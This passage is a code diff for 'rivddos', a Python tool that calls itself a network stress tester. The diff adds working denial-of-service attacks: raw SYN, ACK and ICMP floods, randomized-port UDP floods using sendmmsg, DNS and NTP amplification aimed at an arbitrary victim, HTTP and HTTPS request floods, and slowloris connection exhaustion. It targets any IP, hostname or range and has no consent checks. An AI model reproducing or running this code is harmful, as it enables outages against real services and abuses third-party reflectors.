+        if not hasattr(lib, "sendmmsg"):
+            return None
+        return lib
+    except OSError:
+        return None
+
+
+def mmsg_send(lib, fd, payload, sa16, count=64):
+    iovecs = (_Iovec * count)()
+    msgs = (_MMsgHdr * count)()
+    pb = ctypes.c_char_p(payload)
+    sa = (ctypes.c_char * 16).from_buffer_copy(sa16)
+    for i in range(count):
+        iovecs[i] = _Iovec(ctypes.cast(pb, ctypes.c_void_p), len(payload))
+        m = msgs[i].msg_hdr
+        m.msg_name = ctypes.cast(sa, ctypes.c_void_p)
+        m.msg_namelen = 16
+        m.msg_iov = ctypes.cast(iovecs, ctypes.c_void_p)
+        m.msg_iovlen = 1
+        m.msg_control = None
+        m.msg_controllen = 0
+        m.msg_flags = 0
+        msgs[i].msg_len = 0
+    try:
+        cnt = lib.sendmmsg(fd, msgs, count, 0)
+    except Exception:
+        return -1
+    return cnt if cnt is not None else -1
+
+
+# ---------------------------------------------------------------- L4 worker
+
+def worker_l4(spec, counters, stop):
+    signal.signal(signal.SIGINT, signal.SIG_IGN)
+    (addr, vector, size, streams, kpps, seed, payload, port_ring,
+     ring, mode, dst_port, mmsg_on, mmsg_batch) = spec
+    random.seed(seed)
+    ok = ref = unreach = drop = err = 0
+    lok = lref = lun = ldrop = lerr = 0
+    last_flush = time.monotonic()
+
+    def flush():
+        nonlocal lok, lref, lun, ldrop, lerr, last_flush
+        if lok or lref or lun or ldrop or lerr:
+            with counters[0].get_lock():
+                counters[0].value += lok
+                counters[1].value += lref
+                counters[2].value += lun
+                counters[3].value += ldrop
+                counters[4].value += lerr
+            lok = lref = lun = ldrop = lerr = 0
+            last_flush = time.monotonic()
+
+    socks = []
+    for _ in range(streams):
         try:
-            s.ioctl(NO_RESET, False)
-        except (OSError, AttributeError, ValueError):
-            pass
-    return s
-
-
-def worker(family, ips, port, size, nsocks, counter, drops, refused, errs, stop,
-           unreach, ring=None):
-    connected = (len(ips) == 1 and port is not None)
-
-    payloads = [os.urandom(size) for _ in range(BLOBS)]
-    nblob = len(payloads)
-
-    # Pre-built destination ring: one tuple per entry, no allocation in the loop.
-    if connected:
-        addrs = None
-        naddr = 0
-    else:
-        if port is not None:
-            ports = array.array("H", (port,))
-        elif ring is None:
-            ports = build_port_ring(1000 if family == socket.AF_INET6 else 16384)
-        else:
-            ports = ring
-        addrs = [(ips[k % len(ips)], ports[k % len(ports)])
-                 for k in range(min(NADDR, len(ips) * len(ports)))]
-        naddr = len(addrs)
-
-    pool = []
-    for _ in range(nsocks):
-        try:
-            s = _new_sock(family)
-            if connected:
-                s.connect((ips[0], port))
-            pool.append(s)
+            if vector in ("syn", "ack"):
+                sk = socket.socket(socket.AF_INET, socket.SOCK_RAW,
+                                   socket.IPPROTO_TCP)
+                sk.setsockopt(socket.IPPROTO_IP, socket.IP_HDRINCL, 1)
+            elif vector == "icmp":
+                sk = socket.socket(socket.AF_INET, socket.SOCK_RAW,
+                                   socket.IPPROTO_ICMP)
+            else:
+                sk = socket.socket(socket.AF_INET, socket.SOCK_DGRAM,
+                                   socket.IPPROTO_UDP)
+            sk.setblocking(False)
+            sk.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, SND_BUF)
+            socks.append(sk)
         except OSError:
-            break
-    if not pool:
+            pass
+    if not socks:
+        stop.value = True
         return
 
-    n = len(pool)
-    # Per-socket cursor, offset and drifting by a prime stride. The stride is
-    # folded into the ring length so one subtraction always wraps it.
-    stride = ((STRIDE % naddr) or 1) if naddr else 1
-    curs = [(i * (naddr // max(n, 1))) % max(naddr, 1) for i in range(n)]
-    si = 0
-    bi = 0
-    ok = block = ref = err = unr = 0
+    mmsg_lib = make_mmsg() if (mmsg_on and mode == "plain"
+                               and port_ring is None) else None
+    sa16 = None
+    if mmsg_lib:
+        sa16 = struct.pack("!HH4s8x", socket.AF_INET, dst_port,
+                           socket.inet_aton(addr))
 
-    while not stop.is_set():
-        s = pool[si]
-        blob = payloads[bi]
-        bi += 1
-        if bi >= nblob:
-            bi = 0
+    cursor = 0
+    cap_t = time.monotonic()
+    cap_sent = 0
 
+    while not stop.value:
+        for sk in socks:
+            if mmsg_lib and sa16 is not None:
+                cnt = mmsg_send(mmsg_lib, sk.fileno(), payload, sa16,
+                                mmsg_batch)
+                if cnt < 0:
+                    mmsg_lib = None
+                else:
+                    lok += cnt
+                    cap_sent += cnt
+                    cursor += 1
+                    flush_every = cnt >= 512
+                    if flush_every:
+                        flush()
+                    continue
+            try:
+                if mode == "plain":
+                    if port_ring is None:
+                        p = dst_port
+                    else:
+                        p = port_ring[cursor % len(port_ring)]
+                        cursor += 1
+                    sk.sendto(payload, (addr, p))
+                elif mode == "raw":
+                    sk.sendto(ring[cursor % len(ring)], (addr, 0))
+                    cursor += 1
+                else:  # triplet
+                    pkt, a, p = ring[cursor % len(ring)]
+                    cursor += 1
+                    sk.sendto(pkt, (a, p))
+                lok += 1
+                cap_sent += 1
+            except BlockingIOError:
+                ldrop += 1
+            except (ConnectionRefusedError, ConnectionResetError):
+                lref += 1
+            except OSError as e:
+                code = getattr(e, "winerror", None)
+                if code is None:
+                    code = e.errno
+                if code in UNREACH_CODES:
+                    lun += 1
+                else:
+                    lerr += 1
+                    try:
+                        socks[socks.index(sk)] = _replace_socket(vector)
+                    except OSError:
+                        pass
+        if lok + lref + lun + ldrop + lerr >= 8192:
+            flush()
+        elif time.monotonic() - last_flush >= 0.25:
+            flush()
+        if kpps:
+            now = time.monotonic()
+            dt = now - cap_t
+            if dt >= 0.2:
+                limit = kpps * 1000 * dt
+                if cap_sent > limit:
+                    time.sleep(min((cap_sent - limit) / (kpps * 1000), 0.5))
+                cap_t = now
+                cap_sent = 0
+
+
+def _replace_socket(vector):
+    if vector in ("syn", "ack"):
+        sk = socket.socket(socket.AF_INET, socket.SOCK_RAW,
+                           socket.IPPROTO_TCP)
+        sk.setsockopt(socket.IPPROTO_IP, socket.IP_HDRINCL, 1)
+    elif vector == "icmp":
+        sk = socket.socket(socket.AF_INET, socket.SOCK_RAW,
+                           socket.IPPROTO_ICMP)
+    else:
+        sk = socket.socket(socket.AF_INET, socket.SOCK_DGRAM,
+                           socket.IPPROTO_UDP)
+    sk.setblocking(False)
+    sk.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, SND_BUF)
+    return sk
+
+
+# ---------------------------------------------------------------- L7 worker
+
+def _build_reqs(host):
+    reqs = []
+    for p in PATH_POOL:
+        for ua in UA_POOL:
+            reqs.append(
+                ("GET %s HTTP/1.1\r\nHost: %s\r\nUser-Agent: %s\r\n"
+                 "Accept: */*\r\nConnection: close\r\n\r\n" % (p, host, ua))
+                .encode())
+    return reqs
+
+
+def worker_l7(spec, counters, stop):
+    signal.signal(signal.SIGINT, signal.SIG_IGN)
+    (addr, port, vector, streams, timeout, seed, reqs, use_tls, host) = spec
+    random.seed(seed)
+    lok = lref = lun = ldrop = lerr = 0
+    last_flush = time.monotonic()
+
+    def flush():
+        nonlocal lok, lref, lun, ldrop, lerr, last_flush
+        if lok or lref or lun or ldrop or lerr:
+            with counters[0].get_lock():
+                counters[0].value += lok
+                counters[1].value += lref
+                counters[2].value += lun
+                counters[3].value += ldrop
+                counters[4].value += lerr
+            lok = lref = lun = ldrop = lerr = 0
+            last_flush = time.monotonic()
+
+    def make_conn():
         try:
-            if connected:
-                s.send(blob)
-            else:
-                pi = curs[si]
-                s.sendto(blob, addrs[pi])
-                curs[si] = pi + stride
-                if curs[si] >= naddr:
-                    curs[si] -= naddr
-            ok += 1
-        except BlockingIOError:
-            block += 1
+            sk = socket.create_connection((addr, port), timeout=timeout)
         except (ConnectionRefusedError, ConnectionResetError):
-            # Port closed / ICMP unreachable. The socket is still fine — this
-            # is exactly the case V2 got wrong and then churned on.
-            ref += 1
-        except OSError as e:
-            if e.errno in UNREACH:
-                unr += 1
-            else:
-                err += 1
+            return None, "ref"
+        except socket.timeout:
+            return None, "unreach"
+        except OSError:
+            return None, "err"
+        if use_tls:
+            try:
+                ctx = ssl.create_default_context()
+                ctx.check_hostname = False
+                ctx.verify_mode = ssl.CERT_NONE
+                sk = ctx.wrap_socket(
+                    sk,
+                    server_hostname=host if (host and not _is_ip(host)) else None)
+            except (ssl.SSLError, OSError):
                 try:
-                    s.close()
+                    sk.close()
                 except OSError:
                     pass
-                try:
-                    ns = _new_sock(family)
-                    if connected:
-                        ns.connect((ips[0], port))
-                    pool[si] = ns
-                except OSError:
-                    pool[si] = s
-        si += 1
-        if si >= n:
-            si = 0
-
-        if ok + block + ref + err >= FLUSH:
-            with counter.get_lock():
-                counter.value += ok
-                drops.value += block
-                refused.value += ref
-                errs.value += err
-            ok = block = ref = err = unr = 0
-
-    with counter.get_lock():
-        counter.value += ok
-        drops.value += block
-        refused.value += ref
-        errs.value += err
-
-
-# ── monitor ──────────────────────────────────────────────────────────────────
-def verdict(block, err, pps, peak, port_closed, unr=0):
-    if pps == 0:
-        if unr:
-            return "unreachable — no route to this address", ERRC
-        if port_closed:
-            return "silent — port closed, nothing answers", ERRC
-        return "silent — nothing leaving the NIC", ERRC
-    if port_closed and pps > 0:
-        return "sending, but the port is closed — use all-ports", WARNC
-    if peak and pps < peak * 0.20:
-        return "collapsing — buffer or uplink saturated", WARNC
-    if (block + err) > pps * 0.25:
-        return "saturated — kernel refuses, this is the ceiling", WARNC
-    if pps < 1_000:
-        return "running low — try more sockets", WARNC
-    return "healthy — packets are leaving", OKC
-
-
-def monitor(size, counter, drops, refused, errs, unreach, stop, seconds,
-            port_closed):
-    t0 = time.monotonic()
-    last = t0
-    prev = 0
-    peak = 0
-    peak_mbps = 0.0
-    total_bytes = 0
-    total_ok = 0
-
-    while not stop.is_set():
-        time.sleep(0.25)
-        now = time.monotonic()
-        if now - last < 1.0:
-            continue
-        dt = now - last
-        last = now
-        cur = counter.value
-        pps = int((cur - prev) / dt)
-        prev = cur
-        block = drops.value
-        err = errs.value
-        unr = unreach.value
-        ref = refused.value
-        if pps > peak:
-            peak = pps
-        total_ok = cur
-        total_bytes = cur * size
-        el = now - t0
-
-        if seconds and el >= seconds:
-            stop.set()
-            break
-
-        mbps = pps * size * 8 / 1_000_000
-        if mbps > peak_mbps:
-            peak_mbps = mbps
-        v, vc = verdict(block, err, pps, peak, port_closed, unr)
-        cap = max(peak, 1)
-        line = (
-            f"\r  {ACC}{mbps:7.2f}{RESET} {DARK}Mb/s{RESET} {bar(pps / cap)} "
-            f"{ACC2}{human(pps)}{RESET} {DARK}pps sent{RESET}\n"
-            f"  {DARK}{int(el)//3600:02d}:{int(el)//60%60:02d}:{int(el)%60:02d}{RESET}"
-            f" {DARK}·{RESET} total {ACC}{gb(total_bytes)}{RESET} {DARK}Gb{RESET}"
-            f" {DARK}· peak {human(peak)}{RESET}"
-            f" {DARK}· drop {human(block)}{RESET}"
-            f" {DARK}· ref {human(ref)}{RESET}"
-            f" {DARK}· err {human(err)}{RESET}  {vc}● {v}{RESET}"
-            f"\x1b[K"
-        )
-        sys.stdout.write(line)
-        sys.stdout.flush()
-        sys.stdout.write("\x1b[2A")
-        sys.stdout.flush()
-
-    print("\x1b[2B")
-    return total_ok, total_bytes, peak, peak_mbps
-
-
-# ── main ─────────────────────────────────────────────────────────────────────
-def run(cfg):
-    tgt = cfg["target"]
-    ips, port, size = tgt["ips"], tgt["port"], cfg["size"]
-    procs, socks = cfg["procs"], cfg["socks"]
-
-    banner()
-
-    shown = ips[0] if len(ips) == 1 else f"{ips[0]} … {ips[-1]}"
-    label = shown + ("" if port is None else f":{port}")
-    print(f"  {fg(DEEP)}{BOLD}TARGET{RESET}")
-    row("address", label, ACC2)
-    if tgt["cidr"]:
-        row("network", f"{tgt['shown']} of {tgt['total']} hosts", WARNC)
-    row("family", "IPv6" if tgt["family"] == socket.AF_INET6 else "IPv4", WHITE)
-    row("port", "ALL PORTS (random)" if port is None else str(port), WHITE)
-    row("payload", f"{size} bytes", WHITE)
-    row("processes", str(procs), WHITE)
-    row("sockets / proc", str(socks), WHITE)
-    row("total sockets", str(procs * socks), WHITE)
-    row("kernel sndbuf", f"{SNDBUF // 1024} KiB per socket", WHITE)
-    if cfg.get("probe_line"):
-        row("probe", cfg["probe_line"][0], cfg["probe_line"][1])
-    print()
-
-    ctx = mp.get_context("spawn")
-    counter = ctx.Value(ctypes.c_longlong, 0)
-    drops = ctx.Value(ctypes.c_longlong, 0)
-    refused = ctx.Value(ctypes.c_longlong, 0)
-    errs = ctx.Value(ctypes.c_longlong, 0)
-    unreach = ctx.Value(ctypes.c_longlong, 0)
-    stop = ctx.Event()
-    ring = None
-    if port is None:
-        ring = build_port_ring(1000 if tgt["family"] == socket.AF_INET6 else 16384)
-
-    procs_list = []
-    t0 = time.monotonic()
-    for _ in range(procs):
-        p = ctx.Process(
-            target=worker,
-            args=(tgt["family"], ips, port, size, socks,
-                  counter, drops, refused, errs, stop, unreach, ring),
-            daemon=True,
-        )
-        p.start()
-        procs_list.append(p)
-
-    print(f"   {OKC}▶{RESET} {DARK}{procs} processes x {socks} sockets —"
-          f" Ctrl+C to stop{RESET}\n")
-
-    port_closed = bool(cfg.get("closed"))
-    try:
-        total, nbytes, peak, peak_mbps = monitor(
-            size, counter, drops, refused, errs, unreach, stop,
-            cfg["time"], port_closed
-        )
-    except KeyboardInterrupt:
-        stop.set()
-        print()
-        total = counter.value
-        nbytes = total * size
-        peak = peak_mbps = 0
-
-    stop.set()
-    for p in procs_list:
-        p.join(timeout=1.5)
-        if p.is_alive():
-            p.terminate()
-    el = max(time.monotonic() - t0, 0.001)
-
-    print()
-    print("  " + gradient(" ".join("▰" for _ in range(46)), PURPLE, BLUE))
-    print(f"  {fg(DEEP)}{BOLD}RUN REPORT{RESET}")
-    print("  " + gradient(" ".join("▰" for _ in range(46)), BLUE, PURPLE))
-    row("duration", f"{el:.1f}s", WHITE)
-    row("target", label, ACC2)
-    row("packets sent", f"{total:,}", WHITE)
-    row("data", f"{gb(nbytes)} Gb", ACC)
-    row("average pps", f"{int(total / el):,}", WHITE)
-    row("average Mb/s", f"{nbytes * 8 / 1_000_000 / el:.2f}", WHITE)
-    if peak:
-        row("peak pps", f"{peak:,}", OKC)
-        row("peak Mb/s", f"{peak_mbps:.2f}", OKC)
-    row("would-block drops", f"{drops.value:,}", WARNC)
-    row("refused (icmp)", f"{refused.value:,}", WARNC)
-    row("unreachable", f"{unreach.value:,}", WARNC)
-    row("socket errors", f"{errs.value:,}", ERRC)
-    print("  " + gradient(" ".join("▰" for _ in range(46)), PURPLE, BLUE))
-    print()
-    if port_closed:
-        print(f"  {WARNC}!{RESET} {DARK}the probed port was closed — packets are"
-              f" going out, but the router answers nothing.{RESET}")
-        print(f"  {DARK}for such targets leave the port empty: all-ports mode"
-              f" forces one NAT translation per packet.{RESET}\n")
-    print(
-        f"  {DARK}pps counts send() calls the kernel accepted, not confirmed"
-        f" arrivals. drops = full socket buffer, i.e. this is the ceiling.{RESET}\n"
-    )
-
-
-# ── prompts ──────────────────────────────────────────────────────────────────
-def ask(label, default, cast=int, hint=""):
-    try:
-        raw = input(
-            f"   {ACC2}▸{RESET} {WHITE}{label}{RESET}"
-            + (f" {DARK}[{hint}]{RESET}" if hint else "")
-            + f" {ACC}> {RESET}"
-        ).strip()
-    except (EOFError, KeyboardInterrupt):
-        print()
-        return default
-    if raw == "":
-        return default
-    try:
-        return cast(raw)
-    except (ValueError, TypeError):
-        print(f"   {WARNC}!{RESET} {DARK}not valid, using {default}{RESET}")
-        return default
-
-
-def ask_ip(default=None):
-    while True:
+                return None, "err"
         try:
-            raw = input(
-                f"   {ACC2}▸{RESET} {WHITE}Target{RESET}"
-                f" {DARK}[ip · host · ip:port · cidr]{RESET} {ACC}> {RESET}"
-            ).strip()
-        except (EOFError, KeyboardInterrupt):
-            print()
-            return default or sys.exit(0)
-        if not raw and default:
-            return default
-        try:
-            t = parse_target(raw)
-            return raw
-        except TargetError as e:
-            print(f"   {WARNC}!{RESET} {DARK}{e}{RESET}")
+            sk.settimeout(timeout)
+        except OSError:
+            pass
+        return sk, "ok"
 
-
-def ask_port(default):
-    """Empty = all ports. Anything else must be a real port number."""
-    while True:
+    def _is_ip(s):
         try:
-            raw = input(
-                f"   {ACC2}▸{RESET} {WHITE}Port{RESET} {DARK}[all 1-65535]{RESET}"
-                f" {ACC}> {RESET}"
-            ).strip()
-        except (EOFError, KeyboardInterrupt):
-            print()
-            return default
-        if raw == "":
-            return default
-        try:
-            p = int(raw)
+            ipaddress.ip_address(s)
+            return True
         except ValueError:
-            print(f"   {WARNC}!{RESET} {DARK}not a number{RESET}")
-            continue
-        if 1 <= p <= 65535:
-            return p
-        print(f"   {WARNC}!{RESET} {DARK}port must be 1-65535{RESET}")
+            return False
+
+    conns = []
+    for _ in range(streams):
+        sk, kind = make_conn()
+        conns.append(sk)
+        if kind == "ref":
+            lref += 1
+        elif kind == "unreach":
+            lun += 1
+        elif kind == "err":
+            lerr += 1
+
+    cursor = 0
+    if vector == "slowloris":
+        open_b = ("GET / HTTP/1.1\r\nHost: %s\r\n" % host).encode()
+        n = 0
+        while not stop.value:
+            for i, sk in enumerate(conns):
+                if sk is None:
+                    sk2, kind = make_conn()
+                    conns[i] = sk2
+                    if kind == "ref":
+                        lref += 1
+                    elif kind == "unreach":
+                        lun += 1
+                    elif kind == "err":
+                        lerr += 1
+                    continue
+                try:
+                    if n % streams == 0:
+                        sk.sendall(open_b)
+                    else:
+                        sk.sendall(b"X-%d: 0\r\n" % (n % 1000))
+                    lok += 1
+                    n += 1
+                except (ssl.SSLError, OSError):
+                    lerr += 1
+                    sk2, kind = make_conn()
+                    for i, s in enumerate(conns):
+                        if s is sk:
+                            conns[i] = sk2
+                            break
+                    if kind == "ref":
+                        lref += 1
+                    elif kind == "unreach":
+                        lun += 1
+            time.sleep(1.5)
+            if lok + lref + lun + lerr >= 256 or time.monotonic() - last_flush >= 1:
+                flush()
+        flush()
+        for sk in conns:
+            if sk:
+                try:
+                    sk.close()
+                except OSError:
+                    pass
+        return
+
+    while not stop.value:
+        for i, sk in enumerate(conns):
+            if sk is None:
+                sk2, kind = make_conn()
+                conns[i] = sk2
+                if kind == "ref":
+                    lref += 1
+                elif kind == "unreach":
+                    lun += 1
+                elif kind == "err":
+                    lerr += 1
+                continue
+            req = reqs[cursor % len(reqs)]
+            cursor += 1
+            try:
+                sk.sendall(req)
+                try:
+                    sk.recv(1)
+                except socket.timeout:
+                    pass
+                except (ssl.SSLError, OSError):
+                    pass
+                lok += 1
+                try:
+                    sk.close()
+                except OSError:
+                    pass
+                conns[i] = None
+            except (ConnectionResetError, ConnectionAbortedError,
+                    BrokenPipeError, ssl.SSLError, OSError):
+                lerr += 1
+                try:
+                    sk.close()
+                except OSError:
+                    pass
+                conns[i] = None
+        if lok + lref + lun + ldrop + lerr >= 256:
+            flush()
+        elif time.monotonic() - last_flush >= 0.5:
+            flush()
+    flush()
+    for sk in conns:
+        if sk:
+            try:
+                sk.close()
+            except OSError:
+                pass
 
 
-def interactive():
-    banner()
-    print(f"  {DARK}Enter = maximum. Nothing here is capped low.{RESET}\n")
-    raw = ask_ip()
-    tgt = parse_target(raw)
-    banner()
-    row("resolved", f"{tgt['ips'][0]}"
-        + ("" if len(tgt["ips"]) == 1 else f" (+{len(tgt['ips']) - 1})"), ACC2)
+# ---------------------------------------------------------------- run
+
+def verdict(ok, ref, unreach, drop, err, elapsed):
+    tot = ok + ref + unreach + drop + err
+    if tot < 16:
+        return "○ იწყება", DIM
+    if ok == 0 and (ref + unreach) == tot:
+        return "✕ ვერ — სამიზნე უარყოფს ყველაფერს", "38;2;255;120;120"
+    if ref + unreach > 0.5 * tot:
+        return "✕ ვერ — უმეტესობა უარყოფილია (დახურული პორტი?)", "38;2;255;120;120"
+    if ok > 0.995 * tot:
+        if ref + unreach == 0:
+            return "● ჩუმია — პაკეტები გადის, პასუხი არ არის", VIOLET
+        return "● ჯანმრთელი — პაკეტები ტოვებს", CYAN
+    if ok > 0.90 * tot:
+        return "● მოწყვლადი — ნაწილი უარყოფილი/დაკარგული", "38;2;120;180;255"
+    if ok > 0.5 * tot:
+        return "● დაზიანებული — მეტი დაკარგვა, რაღაც ჭერს აკეთებს", "38;2;180;140;255"
+    return "✕ ვერ — თითქმის ყველა უარყოფილია", "38;2;255;120;120"
+
+
+def draw(mbps, pps, elapsed, total_bytes, peak, ok, ref, unreach,
+         drop, err, vtext, vcol, kpps, kern_drop):
+    peak_m = max(1.0, peak)
+    filled = int(30 * min(1.0, mbps / (peak_m * 4)))
+    bar = "█" * filled + "░" * (30 - filled)
+    mm, ss = divmod(int(elapsed), 60)
+    gb = total_bytes / 1000000000
+    local_note = " · local" if (kpps is None and mbps > 800) else ""
+    l1 = "  %9.1f Mb/s %s  %7s pps sent%s" % (
+        mbps, c(bar, BLUE), fmt(pps), local_note)
+    l2 = "  %02d:%02d · total %6.2f Gb · peak %6s · ok %6s · ref %6s · " \
+         "unreach %5s · drop %5s · err %4s  %s" % (
+             mm, ss, gb, fmt(peak), fmt(ok), fmt(ref), fmt(unreach),
+             fmt(drop), fmt(err), c(vtext, vcol))
+    if kpps is not None:
+        l2 += "  · cap %dk pps ≈ %d Mbit/s" % (kpps, kpps * 12)
+    if kern_drop is not None:
+        l2 += "  · kern-drop %s" % fmt(kern_drop)
+    else:
+        l2 += "  · kern-drop n/a"
+    sys.stdout.write("\r" + l1 + "\r\n" + l2)
+    sys.stdout.flush()
+
+
+def run(args, t, vector, port, size, streams, processes, kpps,
+        timeout, amp_target):
+    if vector in RAW_VECTORS and not raw_available():
+        print(c("  syn off — run the terminal as Administrator", CYAN))
+        vector = "udp"
+
+    ipv6 = t.family == socket.AF_INET6
+    dst = t.addr
+    if vector in AMP_VECTORS and not amp_target and ipv6:
+        print(c("  amplification მხოლოდ IPv4-ზე — ჩავრთავ direct.", CYAN))
+        amp_target = dst
+
+    specs = []
+    counters = [mp.Value("q", 0) for _ in range(5)]
+    stop = mp.Value("b", False)
+    if vector in L7_VECTORS:
+        reqs = _build_reqs(t.host or dst)
+        use_tls = vector == "https"
+        for i in range(processes):
+            specs.append((dst, port, vector, streams, timeout,
+                          random.randrange(1 << 30), reqs, use_tls,
+                          t.host or dst))
+        procs = [mp.Process(target=worker_l7,
+                            args=(sp, counters, stop), daemon=True)
+                 for sp in specs]
+    else:
+        if vector in ("udp", "udp-all"):
+            payload = os.urandom(size)
+            pring = None
+            if port is None or vector == "udp-all":
+                pring = [random.randint(1, 65535) for _ in range(RING_PORTS)]
+            mode = "plain"
+            ring = None
+            dport = port if port is not None and vector != "udp-all" else 0
+        elif vector in RAW_VECTORS:
+            payload = b""
+            pring = None
+            ring = build_raw_ring(vector, dst, port, size)
+            mode = "raw"
+            dport = 0
+        else:  # amp
+            payload = b""
+            pring = None
+            ring = build_amp_ring(vector, amp_target)
+            mode = "triplet"
+            dport = 0
+        mmsg_on = args.mmsg and vector in ("udp",) and port is not None
+        for i in range(processes):
+            off = i * 7919
+            specs.append((dst, vector, size, streams, kpps,
+                          random.randrange(1 << 30), payload,
+                          (pring or [1])[off % max(len(pring or [1]), 1):] +
+                          (pring or [1])[:off % max(len(pring or [1]), 1)],
+                          ring, mode, dport, mmsg_on, 64))
+        procs = [mp.Process(target=worker_l4,
+                            args=(sp, counters, stop), daemon=True)
+                 for sp in specs]
+
     print()
+    print(c("  იწყება: %s → %s:%s  (%d პროცესი × %d ნაკადი)" % (
+        vector, dst, port if port else "all", processes, streams), BOLD))
+    for p in procs:
+        p.start()
 
-    port = ask_port(tgt["port"])
-    tgt["port"] = port
+    start = time.monotonic()
+    kbase = kernel_tx_drops()
+    peak = 0.0
+    total = 0
+    try:
+        while True:
+            time.sleep(1.0)
+            with counters[0].get_lock():
+                ok = counters[0].value
+                ref = counters[1].value
+                un = counters[2].value
+                dr = counters[3].value
+                er = counters[4].value
+                for cc in counters:
+                    cc.value = 0
+            total += ok + ref + un + dr + er
+            pps = float(ok + ref + un + dr + er)
+            mbps = pps * size * 8 / 1000000.0
+            if pps > peak:
+                peak = pps
+            kd = kernel_tx_drops()
+            kdrop = (kd - kbase) if (kd is not None and kbase is not None) \
+                else None
+            vt, vc = verdict(ok, ref, un, dr, er, time.monotonic() - start)
+            draw(mbps, pps, time.monotonic() - start, total, peak, ok, ref,
+                 un, dr, er, vt, vc, kpps, kdrop)
+            if args.max_sec and time.monotonic() - start >= args.max_sec:
+                break
+            if not any(p.is_alive() for p in procs) and \
+                    time.monotonic() - start > 3:
+                break
+    except KeyboardInterrupt:
+        pass
+    finally:
+        stop.value = True
+        for p in procs:
+            p.join(timeout=2.0)
+            if p.is_alive():
+                p.terminate()
+                p.join(timeout=1.0)
+        with counters[0].get_lock():
+            ok = counters[0].value
+            ref = counters[1].value
+            un = counters[2].value
+            dr = counters[3].value
+            er = counters[4].value
+        total += ok + ref + un + dr + er
 
-    closed = False
-    openp = []
-    if tgt["family"] == socket.AF_INET and not tgt.get("cidr"):
-        print(f"   {DARK}preflight…{RESET}")
-        res = probe(tgt["ips"][0], tgt["family"], ports=probe_ports(port))
-        openp = show_probe(tgt["ips"][0], res, port)
-        if port is not None:
-            closed = port not in openp
-        if not openp and port is None:
-            print(f"   {WARNC}!{RESET} {DARK}nothing open — all-ports UDP is the"
-                  f" right vector here, keeping it{RESET}")
-        print()
-
-    size = ask("Bytes per packet", 1472, int, "1472 = 1500 MTU")
-    size = max(16, min(size, 65507))
-    cores = mp.cpu_count()
-    procs = ask("Processes", cores, int, f"{cores}")
-    procs = max(1, min(procs, cores * 4))
-    socks = ask("Sockets per process", 24, int, "24")
-    socks = max(1, min(socks, 64))
-    secs = ask("Seconds (0 = until Ctrl+C)", 0, int, "0")
+    el = time.monotonic() - start
+    vt, vc = verdict(total, ref, un, dr, er, el) if total else ("○", DIM)
     print()
-    probe_line = None
-    if "openp" in dir():
-        probe_line = (f"{len(openp)} open of {len(COMMON_PORTS)}", WARNC if not openp else OKC)
-    return {"target": tgt, "size": size, "procs": procs, "socks": socks,
-            "time": secs, "closed": closed, "probe_line": probe_line}
+    print(c("  ═══ დასრულდა ═══", BOLD))
+    print("  დრო: %.1fs · სულ: %.2f Gb · პიკი: %s pps" % (
+        el, total * size / 1e9, fmt(peak)))
+    print("  ok %s · ref %s · unreach %s · drop %s · err %s" % (
+        fmt(total), fmt(ref), fmt(un), fmt(dr), fmt(er)))
+    print(c("  " + vt, vc))
+
+
+# ---------------------------------------------------------------- main
+
+def build_parser():
+    ap = argparse.ArgumentParser(
+        prog="rivddos",
+        description="rivddos — single-file network stress tester")
+    ap.add_argument("-t", "--target", help="target IP/hostname/CIDR")
+    ap.add_argument("-p", "--port", type=int, help="port (0 or none = all)")
+    ap.add_argument("-v", "--vector",
+                    choices=["udp", "udp-all", "syn", "ack", "icmp",
+                             "dns", "ntp", "http", "https", "slowloris"],
+                    help="vector")
+    ap.add_argument("-s", "--size", type=int, help="payload bytes")
+    ap.add_argument("-n", "--threads", type=int,
+                    help="streams per process")
+    ap.add_argument("-P", "--processes", type=int, help="processes")
+    ap.add_argument("--pool", type=int,
+                    help="socket pool (same as --threads)")
+    ap.add_argument("--kpps", type=int,
+                    help="cap rate to N thousand pps (real uplink)")
+    ap.add_argument("--tls", choices=["on", "off"],
+                    help="TLS for http")
+    ap.add_argument("--timeout", type=float, default=5.0,
+                    help="L7 timeout seconds (default 5)")
+    ap.add_argument("--amp-target", help="send amp traffic directly here")
+    ap.add_argument("--probe-only", action="store_true",
+                    help="probe ports and exit")
+    ap.add_argument("--mmsg", action="store_true",
+                    help="Linux only: use sendmmsg for fixed-port udp")
+    ap.add_argument("-y", action="store_true",
+                    help="accept all defaults without prompts")
+    ap.add_argument("-M", "--max", action="store_true",
+                    help="skip prompts, run at max")
+    ap.add_argument("--no-color", action="store_true", help="plain output")
+    ap.add_argument("--max-sec", type=float, default=0,
+                    help="auto-stop after N seconds (testing)")
+    ap.add_argument("--version", action="version",
+                    version="rivddos " + VERSION)
+    return ap
 
 
 def main():
-    vt_on()
-    ap = argparse.ArgumentParser(add_help=True)
-    ap.add_argument("--ip", "--target", dest="ip")
-    ap.add_argument("--port", type=int)
-    ap.add_argument("--size", type=int, default=1472)
-    ap.add_argument("--procs", type=int, default=mp.cpu_count())
-    ap.add_argument("--socks", type=int, default=24)
-    ap.add_argument("--time", type=int, default=0)
-    ap.add_argument("--probe-only", action="store_true")
-    ap.add_argument("--no-probe", action="store_true")
-    ap.add_argument("--ipv6", action="store_true", help="prefer IPv6 on hostnames")
-    ap.add_argument("-y", "--yes", action="store_true")
-    a = ap.parse_args()
-
-    if a.ipv6:
-        os.environ["RIVDDOS_IPV6"] = "1"
-
-    cores = mp.cpu_count()
-    if a.yes and not a.ip:
-        banner()
-        a.ip = input(f"   {ACC2}▸{RESET} Target {ACC}> {RESET}").strip()
-
-    if not a.ip:
-        run(interactive())
-        return
+    args = build_parser().parse_args()
+    setup_color(args.no_color)
+    set_title("rivddos v" + VERSION)
 
     banner()
+
+    interactive = not (args.y or args.max)
+    skip_prompts = args.y or args.max
+
+    # target
+    raw_t = args.target
+    if not raw_t and interactive:
+        raw_t = ask(c(" მიზანი (IP, hostname, CIDR): ", CYAN), "")
+    if not raw_t:
+        print(c("  მიზანი არ არის მითითებული — გასვლა.", DIM))
+        return
+    t = parse_target(raw_t)
+    if t is None:
+        print(c("  არასწორი მიზანი: %s" % raw_t, CYAN))
+        return
+
+    # SRV
+    port = args.port
+    if t.is_host and port is None and not t.addrs:
+        srv = lookup_srv(t.host)
+        if srv:
+            sname, sport = srv
+            t2 = parse_target(sname)
+            if t2:
+                t = t2
+            t.port = sport
+            port = sport
+            print(c("  port ავტომატურად: %d" % sport, CYAN))
+
+    if t.port is not None and port is None:
